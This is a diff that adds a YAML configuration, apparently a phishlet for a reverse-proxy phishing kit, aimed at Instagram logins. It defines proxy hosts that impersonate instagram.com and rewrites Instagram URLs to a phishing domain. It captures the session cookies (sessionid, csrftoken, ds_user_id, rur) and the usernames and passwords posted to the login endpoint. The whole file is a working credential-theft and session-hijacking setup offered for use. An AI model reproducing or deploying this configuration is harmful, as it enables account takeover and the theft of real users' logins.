@@ -1,0 +1,26 @@
+name: 'instagram'
+author: '@rtlphishletgen'
+min_ver: '3.2.0'
+proxy_hosts:
+  - {phish_sub: 'www', orig_sub: 'www', domain: 'instagram.com', session: true, is_landing: true, auto_filter: true}
+  - {phish_sub: 'www', orig_sub: 'www', domain: 'instagram.com', session: false, is_landing: false}
+sub_filters:
+  - {triggers_on: 'instagram.com', orig_sub: 'www', domain: 'instagram.com', search: 'https://www.instagram.com', replace: 'https://www.{phish_domain}', mimes: ['text/html', 'application/json']}
+  - {triggers_on: 'instagram.com', orig_sub: 'www', domain: 'instagram.com', search: '"www.instagram.com"', replace: '"www.{phish_domain}"', mimes: ['text/html', 'application/json']}
+auth_tokens:
+  - domain: '.instagram.com'
+    keys: ['csrftoken', 'sessionid', 'ds_user_id', 'rur']
+credentials:
+  username:
+    key: 'username'
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: 'password'
+    search: '(.*)'
+    type: 'post'
+auth_urls:
+  - '/accounts/login/'
+login:
+  domain: 'www.instagram.com'
+  path: '/accounts/login/ajax/'
